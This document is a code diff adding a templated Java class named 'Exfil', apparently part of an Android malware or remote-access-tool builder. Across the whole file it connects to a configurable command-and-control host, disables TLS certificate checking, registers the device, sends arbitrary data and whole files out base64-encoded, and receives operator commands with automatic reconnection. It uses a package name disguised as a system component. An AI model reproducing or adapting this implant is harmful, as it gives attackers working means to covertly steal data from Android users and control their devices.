@@ -1,0 +1,315 @@
+package {{ config.android.package | default('com.android.system.manager') }};
+
+import java.io.*;
+import java.net.*;
+import java.nio.charset.StandardCharsets;
+import java.security.SecureRandom;
+import java.util.UUID;
+import java.util.concurrent.LinkedBlockingQueue;
+import java.util.concurrent.TimeUnit;
+import java.util.concurrent.atomic.AtomicBoolean;
+import java.util.concurrent.locks.ReentrantLock;
+
+import javax.net.ssl.SSLSocketFactory;
+import javax.net.ssl.SSLContext;
+import javax.net.ssl.TrustManager;
+import javax.net.ssl.X509TrustManager;
+
+public class Exfil {
+    private static final String WS_HOST = "{{ config.c2_host | default('10.0.0.1') }}";
+    private static final int WS_PORT = {{ config.ws_port | default(8765) }};
+    private static final boolean WS_SSL = {{ 'true' if config.ws_port | default(8765) | int in [443, 8443, 8765] else 'false' }};
+    private static final String AUTH_TOKEN = "{{ config.http_auth_token | default('') }}";
+
+    private static final ReentrantLock connLock = new ReentrantLock();
+    private static final LinkedBlockingQueue<String> cmdQueue = new LinkedBlockingQueue<>();
+    private static final AtomicBoolean running = new AtomicBoolean(false);
+
+    private static volatile String sessionId;
+    private static volatile boolean identified = false;
+    private static volatile Socket socket;
+    private static volatile InputStream sockIn;
+    private static volatile OutputStream sockOut;
+    private static final Object writeLock = new Object();
+
+    private static Thread readerThread;
+    private static final SecureRandom rng = new SecureRandom();
+
+    public static String getSessionId() { return sessionId; }
+
+    public static boolean connect() {
+        if (identified && socket != null && !socket.isClosed()) return true;
+        connLock.lock();
+        try {
+            if (identified && socket != null && !socket.isClosed()) return true;
+            if (sessionId == null)
+                sessionId = UUID.randomUUID().toString().replace("-", "").substring(0, 12) + "_android";
+            doConnect();
+            sendIdent();
+            identified = true;
+            startReader();
+            return true;
+        } catch (Exception e) {
+            identified = false;
+            closeSocket();
+            return false;
+        } finally {
+            connLock.unlock();
+        }
+    }
+
+    private static void doConnect() throws Exception {
+        Socket raw;
+        if (WS_SSL) {
+            SSLContext ctx = SSLContext.getInstance("TLS");
+            ctx.init(null, new TrustManager[]{new X509TrustManager() {
+                public void checkClientTrusted(java.security.cert.X509Certificate[] c, String a) {}
+                public void checkServerTrusted(java.security.cert.X509Certificate[] c, String a) {}
+                public java.security.cert.X509Certificate[] getAcceptedIssuers() { return new java.security.cert.X509Certificate[0]; }
+            }}, rng);
+            SSLSocketFactory sf = ctx.getSocketFactory();
+            raw = sf.createSocket(WS_HOST, WS_PORT);
+        } else {
+            raw = new Socket();
+            raw.connect(new InetSocketAddress(WS_HOST, WS_PORT), 15000);
+        }
+        raw.setSoTimeout(0);
+        raw.setKeepAlive(true);
+        sockIn = raw.getInputStream();
+        sockOut = raw.getOutputStream();
+        socket = raw;
+
+        byte[] keyBytes = new byte[16];
+        rng.nextBytes(keyBytes);
+        String wsKey = android.util.Base64.encodeToString(keyBytes, android.util.Base64.NO_WRAP);
+
+        String path = "/ws";
+        StringBuilder req = new StringBuilder();
+        req.append("GET ").append(path).append(" HTTP/1.1\r\n");
+        req.append("Host: ").append(WS_HOST).append(":").append(WS_PORT).append("\r\n");
+        req.append("Upgrade: websocket\r\n");
+        req.append("Connection: Upgrade\r\n");
+        req.append("Sec-WebSocket-Key: ").append(wsKey).append("\r\n");
+        req.append("Sec-WebSocket-Version: 13\r\n");
+        if (!AUTH_TOKEN.isEmpty())
+            req.append("X-Grevikt-Build: ").append(AUTH_TOKEN).append("\r\n");
+        req.append("\r\n");
+
+        sockOut.write(req.toString().getBytes(StandardCharsets.UTF_8));
+        sockOut.flush();
+
+        BufferedReader br = new BufferedReader(new InputStreamReader(sockIn, StandardCharsets.UTF_8));
+        String statusLine = br.readLine();
+        if (statusLine == null || !statusLine.contains("101"))
+            throw new IOException("WS handshake failed: " + statusLine);
+        String line;
+        while ((line = br.readLine()) != null && !line.isEmpty()) { /* consume headers */ }
+    }
+
+    private static void sendIdent() throws IOException {
+        String hostname = android.os.Build.MODEL.replaceAll("[^A-Za-z0-9\\-_]", "_");
+        String payload = "IDENT|" + sessionId + "|" + hostname + "|android|android";
+        writeTextFrame(payload);
+    }
+
+    private static void startReader() {
+        if (running.getAndSet(true)) return;
+        readerThread = new Thread(() -> {
+            int backoff = 1000;
+            while (running.get()) {
+                try {
+                    if (socket == null || socket.isClosed()) {
+                        Thread.sleep(backoff);
+                        backoff = Math.min(backoff * 2, 60000);
+                        identified = false;
+                        connect();
+                        if (identified) backoff = 1000;
+                        continue;
+                    }
+                    backoff = 1000;
+                    readLoop();
+                } catch (Exception e) {
+                    closeSocket();
+                    identified = false;
+                }
+            }
+        }, "ws-reader");
+        readerThread.setDaemon(true);
+        readerThread.start();
+    }
+
+    private static void readLoop() throws IOException {
+        while (socket != null && !socket.isClosed()) {
+            int b0 = sockIn.read();
+            if (b0 < 0) throw new IOException("EOF");
+            int b1 = sockIn.read();
+            if (b1 < 0) throw new IOException("EOF");
+
+            int opcode = b0 & 0x0F;
+            boolean masked = (b1 & 0x80) != 0;
+            long payloadLen = b1 & 0x7F;
+
+            if (payloadLen == 126) {
+                payloadLen = ((sockIn.read() & 0xFF) << 8) | (sockIn.read() & 0xFF);
+            } else if (payloadLen == 127) {
+                payloadLen = 0;
+                for (int i = 0; i < 8; i++)
+                    payloadLen = (payloadLen << 8) | (sockIn.read() & 0xFF);
+            }
+
+            byte[] maskKey = null;
+            if (masked) {
+                maskKey = new byte[4];
+                readFully(sockIn, maskKey);
+            }
+
+            if (payloadLen > 4 * 1024 * 1024) throw new IOException("Frame too large");
+            byte[] payload = new byte[(int) payloadLen];
+            readFully(sockIn, payload);
+
+            if (masked && maskKey != null) {
+                for (int i = 0; i < payload.length; i++)
+                    payload[i] ^= maskKey[i % 4];
+            }
+
+            switch (opcode) {
+                case 0x1: // text
+                    String msg = new String(payload, StandardCharsets.UTF_8);
+                    cmdQueue.offer(msg);
+                    break;
+                case 0x2: // binary
+                    cmdQueue.offer(new String(payload, StandardCharsets.UTF_8));
+                    break;
+                case 0x8: // close
+                    throw new IOException("Server closed");
+                case 0x9: // ping
+                    writePong(payload);
+                    break;
+                case 0xA: // pong
+                    break;
+            }
+        }
+    }
+
+    private static void readFully(InputStream in, byte[] buf) throws IOException {
+        int off = 0;
+        while (off < buf.length) {
+            int n = in.read(buf, off, buf.length - off);
+            if (n < 0) throw new IOException("EOF during read");
+            off += n;
+        }
+    }
+
+    public static void close() {
+        running.set(false);
+        identified = false;
+        closeSocket();
+    }
+
+    private static void closeSocket() {
+        try { if (socket != null) socket.close(); } catch (Exception ignored) {}
+        socket = null;
+        sockIn = null;
+        sockOut = null;
+    }
+
+    public static void send(String tag, byte[] data) {
+        for (int attempt = 0; attempt < 2; attempt++) {
+            try {
+                if (!connect()) return;
+                String b64 = android.util.Base64.encodeToString(data, android.util.Base64.NO_WRAP);
+                writeTextFrame(tag + "|" + sessionId + "|" + b64);
+                return;
+            } catch (Exception e) {
+                identified = false;
+                closeSocket();
+            }
+        }
+    }
+
+    public static void send(String tag, String text) {
+        try { send(tag, text.getBytes(StandardCharsets.UTF_8)); } catch (Exception ignored) {}
+    }
+
+    public static void sendFile(String tag, File file) {
+        try {
+            byte[] data = readFile(file);
+            if (data != null) send(tag, data);
+        } catch (Exception ignored) {}
+    }
+
+    private static byte[] readFile(File f) {
+        try (FileInputStream fis = new FileInputStream(f)) {
+            byte[] buf = new byte[(int) f.length()];
+            fis.read(buf);
+            return buf;
+        } catch (Exception e) { return null; }
+    }
+
+    public static String pollCmd() {
+        try {
+            String msg = cmdQueue.poll({{ config.sleep_interval | default(5000) }}, TimeUnit.MILLISECONDS);
+            return msg;
+        } catch (InterruptedException e) {
+            return null;
+        }
+    }
+
+    public static void sendBinary(byte[] data) {
+        try {
+            if (!connect()) return;
+            writeBinaryFrame(data);
+        } catch (Exception e) {
+            identified = false;
+            closeSocket();
+        }
+    }
+
+    private static void writeTextFrame(String msg) throws IOException {
+        byte[] payload = msg.getBytes(StandardCharsets.UTF_8);
+        writeFrame(0x1, payload);
+    }
+
+    private static void writeBinaryFrame(byte[] payload) throws IOException {
+        writeFrame(0x2, payload);
+    }
+
+    private static void writePong(byte[] payload) throws IOException {
+        writeFrame(0xA, payload);
+    }
+
+    private static void writeFrame(int opcode, byte[] payload) throws IOException {
+        synchronized (writeLock) {
+            if (sockOut == null) throw new IOException("Not connected");
+            ByteArrayOutputStream frame = new ByteArrayOutputStream();
+
+            frame.write(0x80 | opcode); // FIN + opcode
+
+            byte[] maskKey = new byte[4];
+            rng.nextBytes(maskKey);
+
+            int len = payload.length;
+            if (len < 126) {
+                frame.write(0x80 | len); // MASK bit + length
+            } else if (len < 65536) {
+                frame.write(0x80 | 126);
+                frame.write((len >> 8) & 0xFF);
+                frame.write(len & 0xFF);
+            } else {
+                frame.write(0x80 | 127);
+                for (int i = 7; i >= 0; i--)
+                    frame.write((int) ((len >> (8 * i)) & 0xFF));
+            }
+
+            frame.write(maskKey);
+
+            byte[] masked = new byte[payload.length];
+            for (int i = 0; i < payload.length; i++)
+                masked[i] = (byte) (payload[i] ^ maskKey[i % 4]);
+            frame.write(masked);
+
+            sockOut.write(frame.toByteArray());
+            sockOut.flush();
+        }
+    }
+}
